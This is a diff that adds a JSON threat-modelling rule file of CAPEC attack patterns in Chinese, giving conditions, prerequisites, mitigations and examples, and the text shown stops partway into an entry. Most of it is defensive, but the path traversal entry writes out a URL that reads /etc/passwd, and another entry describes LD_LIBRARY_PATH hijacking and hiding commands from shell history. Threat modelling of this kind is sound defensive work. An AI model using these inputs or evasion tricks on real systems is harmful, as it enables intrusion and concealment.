@@ -1,0 +1,1580 @@
+[
+  {
+    "SID": "INP01",
+    "target": [
+      "Lambda",
+      "Process"
+    ],
+    "description": "通过环境变量触发缓冲区溢出",
+    "details": "此攻击模式通过操控环境变量导致缓冲区溢出。当攻击者发现可以修改环境变量后，便可能尝试溢出相关缓冲区。此攻击方式利用了系统对环境变量通常存在的隐式信任，从而触发潜在的内存破坏或执行恶意代码。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.usesEnvironmentVariables is True and target.controls.sanitizesInput is False and target.controls.checksInputBounds is False",
+    "prerequisites": "应用程序使用环境变量。可被用户控制的环境变量存在缓冲区溢出风险。该环境变量使用未受信任的数据。用于环境变量的数据未进行校验，例如在将输入复制到缓冲区之前未进行边界检查。",
+    "mitigations": "不要将环境变量暴露给用户。不要在环境变量中使用不受信任的数据。使用可自动执行边界检查的语言或编译器。可使用例如 Sharefuzz（环境变量模糊测试工具）来检测是否存在可被溢出的环境变量。",
+    "example": "攻击示例：$HOME 中的缓冲区溢出。sccw 中的缓冲区溢出漏洞允许本地用户通过 $HOME 环境变量获得 root 权限。攻击示例：TERM 变量溢出。rlogin 程序在处理 TERM 环境变量时发生缓冲区溢出。",
+    "references": "https://capec.mitre.org/data/definitions/10.html, CVE-1999-0906, CVE-1999-0046, http://cwe.mitre.org/data/definitions/120.html, http://cwe.mitre.org/data/definitions/119.html, http://cwe.mitre.org/data/definitions/680.html"
+  },
+  {
+    "SID": "INP02",
+    "target": [
+      "Process"
+    ],
+    "description": "缓冲区溢出攻击",
+    "details": "缓冲区溢出攻击通常利用程序在执行缓冲区操作时缺乏或错误的边界检查。攻击者能向缓冲区写入超出其分配范围的数据，可能导致程序崩溃或被控制流程，使攻击者能够根据其意图劫持执行流程或执行恶意代码。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.controls.checksInputBounds is False",
+    "prerequisites": "目标软件执行缓冲区操作。目标软件未正确执行边界检查。攻击者有能力影响输入数据，以触发缓冲区操作。",
+    "mitigations": "使用能自动进行边界检查的语言或编译器。使用安全函数替代易发生溢出的函数。如果必须使用危险函数，务必进行边界检查。使用编译器保护机制，如 StackGuard、ProPolice 和 /GS 标志。使用静态代码分析工具识别潜在的缓冲区溢出漏洞。",
+    "example": "常见示例：应用程序从用户读取输入并写入到内部缓冲区，但未验证输入数据长度是否超过缓冲区的大小。当用户输入过长的数据时，缓冲区可能溢出，导致程序崩溃或执行恶意代码。另一个示例是某些 Web 服务器使用插件过滤请求，例如用于认证的 SiteMinder 插件。如果攻击者构造超长 URL 或重定向参数，可导致缓冲区溢出并执行任意代码。",
+    "references": "https://capec.mitre.org/data/definitions/100.html, http://cwe.mitre.org/data/definitions/120.html, http://cwe.mitre.org/data/definitions/119.html, http://cwe.mitre.org/data/definitions/680.html"
+  },
+  {
+    "SID": "INP03",
+    "target": [
+      "Server"
+    ],
+    "description": "服务器端包含（SSI）注入",
+    "details": "攻击者可通过 SSI 注入向 Web 应用发送可由 Web 服务器执行的代码。此攻击可实现与跨站脚本相似的效果，例如执行任意代码或泄露敏感信息。虽然 SSI 指令功能弱于完整脚本语言，但仍可用于访问敏感文件（如密码文件）或执行系统命令。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.sanitizesInput is False or target.controls.encodesOutput is False",
+    "prerequisites": "Web 服务器支持并启用了 SSI。用户可控输入能够携带 SSI 指令并被服务器解析。",
+    "mitigations": "在 Apache 中使用 IncludesNOEXEC 禁止执行 SSI。所有用户输入需在使用前严格过滤或编码，移除可能被解释为 SSI 指令的内容。仅在存在强业务需求时启用 SSI，避免增加攻击面。",
+    "example": "某网站所在服务器启用了 SSI。攻击者可在 HTTP 请求头中注入 SSI 指令，并确保请求触发错误被记录到日志中。当管理员查看错误日志时，服务器会解析并执行 SSI 指令，导致攻击成功。",
+    "references": "https://capec.mitre.org/data/definitions/101.html, http://cwe.mitre.org/data/definitions/97.html, http://cwe.mitre.org/data/definitions/74.html, http://cwe.mitre.org/data/definitions/20.html, http://cwe.mitre.org/data/definitions/713.html"
+  },
+  {
+    "SID": "CR01",
+    "target": [
+      "Dataflow",
+      "Server"
+    ],
+    "description": "会话侧劫持（Session Sidejacking）",
+    "details": "会话侧劫持利用用户与目标系统之间的未加密通信通道。攻击者通过嗅探网络流量获取未加密的会话 token，并使用该 token 冒充受害者执行恶意操作。这是会话劫持的一种方式，与基于 XSS、会话固定等方式不同，此方式依赖于窃取有效 token 而无需入侵浏览器或服务器。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "(target.protocol == 'HTTP' or target.usesVPN is False) and target.usesSessionTokens is True",
+    "prerequisites": "攻击者与受害者处于同一 WiFi 网络。受害者与目标系统存在活动会话。通信未使用 SSL/TLS 或 VPN。会话 token 被用于 AJAX 等通信模式并被周期性发送。",
+    "mitigations": "强制使用 HTTPS 或 VPN 进行所有通信。对每次请求更新 session token，并使用加密方式保护 token。使用请求序列号机制检测重放攻击。",
+    "example": "攻击者与受害者使用相同公共 WiFi。由于热点阻止初始 HTTPS 流量，受害者浏览器降级为 HTTP，导致 session token 明文传输。攻击者嗅探流量并窃取 token，进而登录受害者邮箱。",
+    "references": "https://capec.mitre.org/data/definitions/102.html, http://cwe.mitre.org/data/definitions/294.html, http://cwe.mitre.org/data/definitions/614.html, http://cwe.mitre.org/data/definitions/319.html, http://cwe.mitre.org/data/definitions/523.html, http://cwe.mitre.org/data/definitions/522.html"
+  },
+  {
+  "SID": "INP04",
+  "target": [
+    "Server"
+  ],
+  "description": "HTTP 请求分割",
+  "details": "HTTP Request Splitting（亦称 HTTP Request Smuggling）是一种攻击方式，攻击者尝试在原始（外层封装的）HTTP 请求体中插入额外的 HTTP 请求，使浏览器将其视为一个请求，但 Web 服务器却将其解析为两个请求。执行 HTTP 请求分割攻击的方法包括：通过在请求中添加两个 Content-Length 头部，利用不同解析设备对不同头部的处理行为；或者提交带有“Transfer-Encoding: chunked”的请求，使接收方将部分请求体误解析为新的 HTTP 请求；或者使用 HTTP 头部中的双 CR（回车符）技巧。此外，不同 Web 服务器中还存在一些特定解析漏洞，可被用于该类攻击。",
+  "Likelihood Of Attack": "Medium",
+  "severity": "High",
+  "condition": "(target.controls.validatesInput is False or target.controls.validatesHeaders is False) and target.protocol =='HTTP'",
+  "prerequisites": "Web 服务器会处理用户可操控的 HTTP 请求头。",
+  "mitigations": "确保安装最新的 Web 服务器安全补丁。如有可能，请使用 SSL 加密通信。部署能够防御 HTTP 请求分割攻击的 Web 应用防火墙。选用具备严格 HTTP 解析行为的 Web 服务器。",
+  "example": "微软 Internet Explorer 5.01 SP4 及更早版本、6.0 SP2 及更早版本、以及 7.0 中存在一个漏洞，允许未认证的远程攻击者执行 HTTP 请求分割或请求走私攻击。该漏洞源于浏览器在处理某些头部时存在输入验证缺陷，使攻击者可操控相关头部触发请求分割与走私攻击。攻击方式包括跨站脚本、代理缓存污染、会话固定攻击等。在某些情况下，攻击者甚至可以绕过 Web 应用防火墙或过滤设备。微软已确认该漏洞并发布补丁。",
+  "references": "https://capec.mitre.org/data/definitions/105.html, http://cwe.mitre.org/data/definitions/436.html, http://cwe.mitre.org/data/definitions/444.html"
+},
+  {
+    "SID": "CR02",
+    "target": [
+      "Dataflow",
+      "Server"
+    ],
+    "description": "跨站追踪（Cross Site Tracing）",
+    "details": "跨站追踪（XST）允许攻击者窃取受害者的会话 Cookie 及其它在 HTTP 请求头中传输的认证信息。当受害者浏览器与目标 Web 服务器通信时，攻击者通过使恶意脚本在受害者浏览器中运行，诱导浏览器向 Web 服务器发送 HTTP TRACE 请求。如果目标服务器启用了 TRACE 请求，它会返回包含原始 HTTP 请求内容的响应。由于 HTTP TRACE 的定义是回显客户端发送的完整请求，因此其中包含受害者的 Cookie。攻击者即可从响应体中读取 Cookie 并传回其控制的站点。特别需要注意的是，当 Cookie 设置了 httpOnly 属性（无法通过 document.cookie 访问）时，XST 就成为攻击者窃取 Cookie 的可行手段。即便使用 SSL 也无法阻止此类攻击。如果目标系统存在 XSS 漏洞，攻击者可以直接注入脚本发起 TRACE 请求；若目标系统无 XSS，则攻击者需依靠自身站点诱导访问者执行恶意脚本，但由于同源策略限制，攻击者必须寻找额外弱点绕过同源策略。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Very High",
+    "condition": "(target.protocol == 'HTTP' and target.usesSessionTokens is True) and (target.controls.sanitizesInput is False or target.controls.validatesInput is False)",
+    "prerequisites": "目标 Web 服务器启用了 HTTP TRACE；目标系统存在 XSS 或可被利用绕过同源策略的其他弱点；客户端浏览器启用了脚本执行；客户端与服务器之间通过 HTTP 通信。",
+    "mitigations": "管理员应在目标 Web 服务器上禁用 HTTP TRACE。供应商应默认禁用 TRACE。浏览器应打上补丁以防止利用同源策略绕过漏洞。",
+    "example": "攻击者发现某系统存在反射型 XSS，并试图利用该弱点窃取受害者 Cookie。由于 Cookie 设置了 httpOnly 属性，无法直接通过脚本访问，因此攻击者让其脚本调用 IE 浏览器的 XMLHTTP ActiveX 控件向目标服务器发送 HTTP TRACE 请求。目标服务器启用了 TRACE，返回的响应中包含受害者的会话 Cookie。攻击者从响应体中提取 Cookie 并发送回攻击者控制的服务器，然后使用窃取的 Cookie 冒充受害者登录目标系统。",
+    "references": "https://capec.mitre.org/data/definitions/107.html, http://cwe.mitre.org/data/definitions/693.html, http://cwe.mitre.org/data/definitions/648.html"
+  },
+  {
+    "SID": "INP05",
+    "target": [
+      "Server"
+    ],
+    "description": "通过 SQL 注入执行命令行",
+    "details": "攻击者通过常规 SQL 注入方式将恶意数据注入数据库，使其被解释为系统命令。这可能通过直接滥用 MSSQL_xp_cmdshell 等指令完成，也可能通过间接方式实现：攻击者将伪造的命令作为数据写入数据库，后端不安全的应用程序随后读取这些数据并将其作为命令行参数执行，而未进行适当验证，从而使恶意数据“逃逸”至命令执行上下文，最终在主机上执行命令。",
+    "Likelihood Of Attack": "Low",
+    "severity": "Very High",
+    "condition": "target.controls.validatesInput is False",
+    "prerequisites": "应用在写入数据库前未正确验证数据；后端应用隐式信任数据库中的数据；恶意数据会在后端作为命令行参数使用。",
+    "mitigations": "禁用 MSSQL xp_cmdshell 指令。对写入数据库的数据进行严格语法与语义验证。不要隐式信任数据库中的数据，使用前再次验证其安全性，确保不会在命令行参数等敏感场景中被误用。",
+    "example": "Cacti 0.8.6i 及更早版本在 register_argc_argv 启用时存在 SQL 注入漏洞，允许远程攻击者通过 cmd.php 的第二个或第三个参数执行任意 SQL 命令。该漏洞可进一步被利用执行系统命令，因为 SQL 查询结果会在后续被用于 polling_items 数组和 popen 函数。",
+    "references": "https://capec.mitre.org/data/definitions/108.html, http://cwe.mitre.org/data/definitions/89.html, http://cwe.mitre.org/data/definitions/74.html, http://cwe.mitre.org/data/definitions/20.html, http://cwe.mitre.org/data/definitions/78.html, http://cwe.mitre.org/data/definitions/114.html"
+  },
+  {
+    "SID": "INP06",
+    "target": [
+      "Server"
+    ],
+    "description": "通过 SOAP 参数篡改导致 SQL 注入",
+    "details": "攻击者篡改从服务消费者发送到服务提供者的 SOAP 消息参数，以发起 SQL 注入攻击。服务提供者在解析 SOAP 消息后，没有对参数进行充分验证，并使用了不带参数绑定的方式构造 SQL 查询，使攻击者能够控制最终 SQL 的结构。本攻击模式描述了以 SOAP 消息为投递载体的 SQL 注入攻击。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.protocol == 'SOAP' and (target.controls.sanitizesInput is False or target.controls.validatesInput is False)",
+    "prerequisites": "系统使用 SOAP 消息作为通信方式；SOAP 参数在服务端未经过充分验证；服务端在构建 SQL 查询时未使用参数绑定。",
+    "mitigations": "在服务端正确验证、清理与拒绝不合法输入。确保访问数据库时使用预编译语句或其它参数绑定机制，防止攻击者控制 SQL 结构。在数据库层面，确保应用使用的数据库账户仅具备执行必要操作的最小权限。尽可能对预生成视图进行查询，而不是直接查询原始表。",
+    "example": "攻击者使用一个依赖 SOAP 通信的旅游订票系统，通过篡改外发 SOAP 消息中的参数插入破坏 SQL 结构的字符。攻击者发现某些参数位置在注入后系统无响应，从而确定可利用点。攻击者随后构造修改支付金额的 SQL 注入负载并将其嵌入 SOAP 参数中。后台批处理支付系统稍后从数据库中读取被篡改的支付金额并提交到信用卡处理机构，使攻击者以更低金额购票。攻击者需要一定数据库结构知识，这可能来自其它信息泄露漏洞。",
+    "references": "https://capec.mitre.org/data/definitions/110.html, http://cwe.mitre.org/data/definitions/89.html, http://cwe.mitre.org/data/definitions/20.html"
+  },
+  {
+    "SID": "SC01",
+    "target": [
+      "Process"
+    ],
+    "description": "JSON 劫持（又称 JavaScript 劫持）",
+    "details": "攻击者针对使用 JSON 作为客户端与服务器之间传输机制的系统（常见于使用 AJAX 的 Web 2.0 系统），利用浏览器同源策略中的漏洞窃取服务器返回给客户端的 JSON 对象中包含的敏感信息。由于浏览器允许从其他站点加载并执行 JavaScript，攻击者让受害者访问其恶意页面，该页面使用一个 script 标签指向目标系统的 URL，请求返回包含敏感数据的 JSON 对象。同时，该恶意页面包含恶意代码，通过重写用于创建新对象的 JavaScript 函数来拦截 JSON 对象的创建过程，从而在其他处理之前获取 JSON 内容并将其传回攻击者服务器。浏览器的安全模型无法阻止攻击者从其域加载脚本，并拦截来自目标域的 JSON 对象，因为同源策略保护的是 DOM，而非 JSON，因此 JSON 内容可被跨域脚本读取与窃取。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.implementsNonce is False and any(d.format == 'JSON' for d in target.data)",
+    "prerequisites": "客户端与服务器之间使用 JSON 作为传输格式；目标服务器无法区分真实请求与伪造请求；服务器返回的 JSON 对象可以通过 script 标签被攻击者的恶意代码访问。",
+    "mitigations": "确保服务器端能够区分合法请求与伪造请求。防护方式类似于 CSRF：为每个用户会话使用难以猜测的随机 nonce，并要求客户端每次请求必须携带该 nonce，服务器应拒绝不包含 nonce 的请求。在客户端，可通过设计使 JSON 对象内容难以通过 script 标签直接访问。例如在服务器返回的 JavaScript 前添加 while(1) 使 script 标签调用陷入死循环，而合法客户端可在处理前去除该语句；或将返回内容包裹在注释或 HTML 标签中。确保用于获取 JSON 的 URL 不可预测、并对每个会话唯一。尽量避免通过 JSON 向客户端传输敏感数据，因为 JavaScript 本就不适合承担该角色，同源策略也无法保护 JSON。",
+    "example": "Gmail 曾被发现存在 JSON 劫持漏洞，可使攻击者窃取受害者地址簿内容。攻击者向受害者发送电子邮件（确保受害者已登录 Gmail），邮件中带有指向攻击者恶意网站的链接。当受害者点击时，请求（携带受害者的认证 Cookie）会被发送到 Gmail 服务器以获取地址簿数据。返回的 JSON 对象通过 script 标签加载到攻击者页面中。由于 JSON 未赋值给本地变量（否则同源策略会阻止访问），攻击者通过重写数组构造函数来截获 JSON 内容，并将其发送到攻击者控制的服务器。",
+    "references": "https://capec.mitre.org/data/definitions/111.html, http://cwe.mitre.org/data/definitions/345.html, http://cwe.mitre.org/data/definitions/346.html, http://cwe.mitre.org/data/definitions/352.html"
+  },
+  {
+    "SID": "LB01",
+    "target": [
+      "Process",
+      "Lambda"
+    ],
+    "description": "API 操控攻击",
+    "details": "攻击者通过操控系统对 API 的使用或处理方式，对实现该 API 的系统造成安全影响。攻击者可能强迫系统以非预期方式调用 API，或以 API 设计时未预料的方式使用 API。例如，攻击者向应用发送请求，利用一个验证不严格的非标准 API，通过注入元字符或使用替代编码绕过检查，导致 SQL 注入、XSS 或命令执行等漏洞。另一示例是生产环境应禁用的 API 方法未被禁用，导致危险功能暴露在生产系统中。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "target.implementsAPI is True and (target.controls.validatesInput is False or target.controls.sanitizesInput is False)",
+    "prerequisites": "目标系统必须以可被攻击者发现和利用的方式暴露 API 功能。这可能需要攻击者通过逆向工程 API 语法或解密/去混淆客户端与服务器间的通信。",
+    "mitigations": "始终使用 HTTPS 与 SSL 证书。通过防火墙优化阻止未授权访问内部网络。使用强认证与授权机制，例如 OAuth 2.0（允许第三方应用获取 API 的有限访问权限）。使用 IP 白名单与速率限制。",
+    "example": "由于 API 可以像普通 URI 一样通过互联网访问并携带敏感数据，它们暴露的风险与其他网络资源相同，如中间人攻击、CSRF、拒绝服务等。",
+    "references": "https://capec.mitre.org/data/definitions/113.html, http://cwe.mitre.org/data/definitions/227.html"
+  },
+  {
+    "SID": "AA01",
+    "target": [
+      "Server",
+      "Process"
+    ],
+    "description": "认证滥用 / 认证绕过",
+    "details": "攻击者通过利用认证机制固有弱点或实现缺陷，获取应用、服务或设备的未授权访问。认证机制仍在运行，但攻击者通过一系列精心构造的操作获得认证，从而被系统认定为合法用户。本攻击方式利用目标认证流程中的错误假设，如信任关系或随机值生成方式。与“认证绕过”不同，认证滥用意味着攻击者被系统错误认证为合法用户，而认证绕过则是在未被认证情况下直接获取访问。本攻击不依赖会话劫持或其他已认证用户的会话凭据。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.controls.authenticatesSource is False",
+    "prerequisites": "存在某种认证机制（如密码、摘要认证、证书等），但该机制存在缺陷。",
+    "mitigations": "使用强认证与授权机制，例如 OAuth 2.0，为第三方应用提供有限 API 访问权限。",
+    "example": "攻击者之前已获取某设备的未授权访问权限，并利用该权限获取设备上的位置信息、网络信息等敏感内容。",
+    "references": "https://capec.mitre.org/data/definitions/114.html, http://cwe.mitre.org/data/definitions/287.html"
+  },
+  {
+    "SID": "DS01",
+    "target": [
+      "Server"
+    ],
+    "description": "信息探测（Excavation）",
+    "details": "攻击者主动以某种方式探测目标，试图从系统响应中收集可用于攻击的情报。这可以通过正常交互收集系统信息，也可以向系统发送语法错误或非标准数据以触发异常，从而获取错误消息、堆栈信息、配置路径或数据库结构等信息。攻击者还可能操控 URI 查询参数，使其生成无效 SQL 查询，或尝试不同路径，以期从服务器返回的响应中获取有价值的数据。",
+    "Likelihood Of Attack": "High",
+    "severity": "Medium",
+    "condition": "(target.controls.sanitizesInput is False or target.controls.validatesInput is False) or target.controls.encodesOutput is False",
+    "prerequisites": "攻击者必须能够与系统进行某种形式的交互。",
+    "mitigations": "减少错误信息或响应输出，仅提供必要的功能消息。移除所有对应用功能无必要的潜在敏感信息。",
+    "example": "攻击者可能通过主动请求或被动监听获取信息。通过利用系统设计或配置中的弱点，攻击者诱使系统泄露超出预期的信息。收集到的信息可帮助攻击者推断系统的弱点、漏洞或可利用的攻击方式，包括配置细节、服务能力、时间行为特征或其他敏感信息。此类攻击通常是后续攻击的准备阶段，但在某些情况下，信息收集本身就是攻击目的。",
+    "references": "https://capec.mitre.org/data/definitions/116.html, http://cwe.mitre.org/data/definitions/200.html"
+  },
+  {
+  "SID": "DE01",
+  "target": [
+    "Dataflow"
+  ],
+  "description": "拦截（Interception）",
+  "details": "攻击者监控目标系统与外部之间传输的数据流，以收集信息。此类攻击可能仅用于窃取敏感数据，也可能作为后续攻击的准备阶段。该攻击模式可能涉及嗅探网络流量，或监听其他类型的数据流（如无线电信号）。攻击者可能主动尝试建立数据流、影响传输内容，或被动监听通信过程。在所有情况下，攻击者都不是该数据流的预期接收者。不同于通过数据泄露被动获取信息的方式，该攻击要求攻击者主动处于能够观察显式通信通道（如网络流量）的位置，并读取其中内容。",
+  "Likelihood Of Attack": "Medium",
+  "severity": "Medium",
+  "condition": "not target.controls.isEncrypted or (target.source.inScope and not target.isResponse and (not target.controls.authenticatesDestination or not target.controls.checksDestinationRevocation)) or target.tlsVersion < target.sink.minTLSVersion",
+  "prerequisites": "目标系统必须通过攻击者可访问的媒介传输数据。",
+  "mitigations": "使用加密技术保护数据传输，使数据仅可被授权方访问。",
+  "example": "攻击者试图阻断、操控或窃听通信，以实现其欲造成的负面技术影响。",
+  "references": "https://capec.mitre.org/data/definitions/117.html, http://cwe.mitre.org/data/definitions/319.html, https://cwe.mitre.org/data/definitions/299.html"
+},
+  {
+    "SID": "DE02",
+    "target": [
+      "Server",
+      "Process"
+    ],
+    "description": "双重编码（Double Encoding）",
+    "details": "攻击者通过对字符进行重复编码（即再次对编码结果进行编码）来混淆请求负载，从而绕过检测非法字符或关键字符串的过滤器，例如用于检测路径穿越或注入攻击的过滤器。过滤器可能能够识别一次编码后的非法字符串，但识别不了二次编码后的内容。例如，路径穿越常用的点号（.）可能被 URL 编码为 %2E，许多过滤器能识别并阻断此编码。但若攻击者将 % 再编码为 %25，即 %252E，某些过滤器将无法检测，而目标系统的解释器仍会将其还原为点号。",
+    "Likelihood Of Attack": "Low",
+    "severity": "Medium",
+    "condition": "target.controls.validatesInput is False or target.controls.sanitizesInput is False",
+    "prerequisites": "目标过滤器无法检测双重编码字符，但目标解释器仍能将双重编码字符还原为原字符；应用能够接收并解码 URL 字符串；应用对 URL 进行的过滤或规范化不足。",
+    "mitigations": "假设所有输入都是恶意的。创建基于需求规范的白名单，仅允许白名单中的输入进入系统。对解码流程进行恶意输入测试。注意各种编码与混淆方式，如 IP 地址编码。避免使用 GET 方式提交表单数据（因数据会附加在 URL 中并易被操控），尽可能使用 POST。所有安全检查必须在数据解码并验证格式正确后执行。避免重复解码，如果解码后仍存在非法字符，应视为可疑并拒绝验证。严格遵循 RFC 标准安全解码 URL。可使用正则匹配安全的 URL 模式，但应避免过度严格导致正常请求被拒。可使用 URLScan 等工具扫描服务器请求。",
+    "example": "双重编码常被用于绕过 XSS 检测并执行 XSS 攻击。由于双重编码绕过了过滤器，恶意代码得以执行。",
+    "references": "https://capec.mitre.org/data/definitions/120.html, http://cwe.mitre.org/data/definitions/173.html, http://cwe.mitre.org/data/definitions/177.html"
+  },
+  {
+    "SID": "API01",
+    "target": [
+      "Process",
+      "Lambda"
+    ],
+    "description": "利用测试 API（Exploit Test APIs）",
+    "details": "攻击者利用默认不安全、且本不应部署在生产环境中的示例、演示或测试 API。某些应用包含用于管理员测试系统的 API，这些 API 在生产环境中应被禁用。测试 API 可能暴露大量诊断信息，本用于管理目的，但也可帮助攻击者制定更精准的攻击策略。此外，测试 API 通常缺乏严格的安全控制，也未经过充分测试，因为它们本不打算用于生产环境，这使其极易成为攻击目标，可能导致严重破坏。",
+    "Likelihood Of Attack": "Low",
+    "severity": "High",
+    "condition": "target.implementsAPI is True",
+    "prerequisites": "目标系统在进入生产环境后仍保留了测试 API，并未移除或加固。",
+    "mitigations": "确保生产系统不包含示例或测试 API，这些接口只能在开发环境中使用。",
+    "example": "由于 API 可像一般 URI 一样通过互联网访问并附带敏感数据，因此同样暴露于中间人攻击、CSRF、拒绝服务等互联网常见风险中。",
+    "references": "https://capec.mitre.org/data/definitions/121.html, http://cwe.mitre.org/data/definitions/489.html"
+  },
+  {
+    "SID": "AC01",
+    "target": [
+      "Server",
+      "Process",
+      "Datastore"
+    ],
+    "description": "权限滥用（Privilege Abuse）",
+    "details": "攻击者利用原本仅供高权限用户或管理员使用的功能，而这些功能错误地暴露给了低权限或普通用户。敏感信息与关键功能必须受到严格访问控制保护，否则低权限用户可能访问本应仅供高权限用户使用的资源。与权限提升不同，权限滥用不需要攻击者提升权限，而是由于配置错误使低权限账户可以直接使用高权限功能；也不同于信任滥用类攻击，本攻击完全依赖系统按照“错误配置”所允许的方式运行。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.controls.hasAccessControl is False or target.controls.authorizesSource is False",
+    "prerequisites": "目标系统的访问控制配置不当，使敏感信息错误地暴露给低权限用户；攻击者拥有某种低权限访问方式。",
+    "mitigations": "使用强认证与授权机制，例如 OAuth 2.0，使应用能够安全地控制 API 访问权限。",
+    "example": "攻击者先前已获得对某设备部分资源的未授权访问，并利用该权限继续获取位置信息、网络信息等敏感内容。",
+    "references": "https://capec.mitre.org/data/definitions/122.html, http://cwe.mitre.org/data/definitions/732.html, http://cwe.mitre.org/data/definitions/269.html"
+  },
+  {
+    "SID": "INP07",
+    "target": [
+      "Process"
+    ],
+    "description": "缓冲区操作操控（Buffer Manipulation）",
+    "details": "攻击者通过操控应用程序与缓冲区之间的交互，读取或修改其本不应访问的数据。缓冲区攻击的特点是攻击目标是缓冲区本身，而不是解析缓冲区内容的逻辑。在几乎所有缓冲区攻击中，写入缓冲区的内容本身并不重要。攻击者通常通过提供超出缓冲区容量的输入，导致程序读取或覆盖其他意外的内存区域。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.controls.usesSecureFunctions is False",
+    "prerequisites": "攻击者必须能找到与缓冲区交互的方式，例如存在漏洞的 C 代码，并能够向该交互点提供输入。",
+    "mitigations": "为了防御缓冲区操控攻击，可采取多种措施。在开发前应考虑选择限制越界访问能力的语言（如 Java）或编译器。如果必须使用容易产生缓冲区问题的语言（如 C），应使用安全函数替代高风险函数；若必须使用危险函数，则必须进行严格的边界检查。此外，可启用 StackGuard、ProPolice、MSVC /GS 等编译器保护机制。操作系统层面也可能提供缓冲区保护能力。",
+    "example": "攻击者找到了与缓冲区交互的方式（如存在漏洞的 C 代码），并能够向该接口提供数据以触发越界读写。",
+    "references": "https://capec.mitre.org/data/definitions/123.html, http://cwe.mitre.org/data/definitions/119.html"
+  },
+  {
+    "SID": "AC02",
+    "target": [
+      "Datastore"
+    ],
+    "description": "共享数据篡改（Shared Data Manipulation）",
+    "details": "攻击者利用多个应用或应用线程之间共享的数据结构，借由篡改数据来影响应用行为。多个应用或多个线程通常通过共享内存访问同一数据。如果攻击者能够操控该共享数据（通常是通过控制其中一个应用或线程），其他使用该数据的应用或线程会继续将被篡改的数据视为可信，从而导致错误的信任假设、进一步的数据损坏，甚至使共享数据的应用发生崩溃或被攻破。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.isShared is True",
+    "prerequisites": "多个应用或线程之间必须共享数据。攻击者必须能够直接或间接操控该共享数据，并使其他用户将其视为有效。通常攻击者需先攻陷其中一个共享应用或线程。",
+    "mitigations": "使用强身份认证和访问控制机制。通信应使用 HTTPS/SSL。",
+    "example": "攻击者成功入侵了某个共享应用或数据存储，从而篡改了所有共享方使用的共享数据。",
+    "references": "https://capec.mitre.org/data/definitions/124.html"
+  },
+  {
+    "SID": "DO01",
+    "target": [
+      "Process",
+      "Server"
+    ],
+    "description": "泛洪攻击（Flooding）",
+    "details": "攻击者通过快速、大量地与目标交互，耗尽目标资源。此类攻击常利用目标在速率限制或流量控制上的弱点。成功的攻击会导致合法用户无法访问服务，甚至使目标崩溃。不同于资源泄漏类攻击（利用逻辑错误消耗资源），泛洪攻击主要依赖请求数量。单位时间内请求越多，越容易压垮目标系统。",
+    "Likelihood Of Attack": "High",
+    "severity": "Medium",
+    "condition": "target.controls.handlesResourceConsumption is False or target.controls.isResilient is False",
+    "prerequisites": "任何需要处理外部请求的系统，在一定规模下都可能受到泛洪攻击影响。",
+    "mitigations": "协议层必须配置明确的容量限制。定义系统在资源达到上限时的行为。对所有请求均实施统一限流，防止攻击者以高于资源恢复速度的速率消耗资源。",
+    "example": "攻击者通过向网络或服务发送巨大流量，试图使其瘫痪。",
+    "references": "https://capec.mitre.org/data/definitions/125.html, http://cwe.mitre.org/data/definitions/404.html, http://cwe.mitre.org/data/definitions/770.html"
+  },
+  {
+    "SID": "HA01",
+    "target": [
+      "Server"
+    ],
+    "description": "路径遍历（Path Traversal）",
+    "details": "攻击者利用路径操控手段，结合目标缺乏输入验证的弱点，访问本不应被普通请求访问的数据。常见方式是在路径中加入“../”导致访问函数跳出预期目录，进入系统根目录或其他敏感路径。攻击者可能直接提供完整的恶意路径，或通过路径分隔符与点号等特殊字符达到跳目录的效果。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.controls.validatesInput is False and target.controls.sanitizesInput is False",
+    "prerequisites": "攻击者必须能够控制请求路径；目标系统未对路径进行充分清理或过滤。",
+    "mitigations": "架构层：正确配置访问控制；最小权限原则；以有限权限运行服务，如使用 chroot 等机制；使用代理终止并清理请求后再转发。实现层：监控关键目录完整性；对所有外部内容进行严格输入验证；使用间接引用替代真实文件名；开发和部署时确保正确的文件权限配置；采用白名单方式过滤文件路径。",
+    "example": "攻击者使用 URL http://example/../../../../../etc/passwd 在未加固的系统上读取敏感文件，如果能够列目录，则可能进一步扩大攻击面。",
+    "references": "https://capec.mitre.org/data/definitions/126.html, http://cwe.mitre.org/data/definitions/22.html"
+  },
+  {
+    "SID": "AC03",
+    "target": [
+      "Process",
+      "Lambda"
+    ],
+    "description": "环境变量值篡改（Subverting Environment Variable Values）",
+    "details": "攻击者直接或间接修改目标软件所使用或依赖的环境变量，使程序偏离其预期行为，从而达到攻击目的。",
+    "Likelihood Of Attack": "High",
+    "severity": "Very High",
+    "condition": "target.usesEnvironmentVariables is True and (target.controls.implementsAuthenticationScheme is False or target.controls.validatesInput is False or target.controls.authorizesSource is False)",
+    "prerequisites": "环境变量可被用户访问；环境变量可被用户输入污染；相关输入缺乏验证；变量封装不当（如类中将变量设为 public ）。",
+    "mitigations": "保护环境变量及其配置文件不被未授权读取或修改。所有输入默认视为不可信，基于需求定义白名单。遵循最小权限原则：无必要读取环境变量的进程不得被授予读取权限。",
+    "example": "修改 TELNET 的 LD_LIBRARY_PATH 可使其加载攻击者提供的伪造动态库。攻击者可上传恶意库文件或利用远程路径加载 DLL。Bash 的 HISTCONTROL 变量若被设置为 ignorespace，可使攻击者在命令前加空格以避免记录历史，实现无痕操作。",
+    "references": "https://capec.mitre.org/data/definitions/13.html, http://cwe.mitre.org/data/definitions/353.html, http://cwe.mitre.org/data/definitions/15.html, http://cwe.mitre.org/data/definitions/74.html, http://cwe.mitre.org/data/definitions/302.html"
+  },
+  {
+    "SID": "DO02",
+    "target": [
+      "Process",
+      "Server",
+      "Datastore",
+      "Lambda"
+    ],
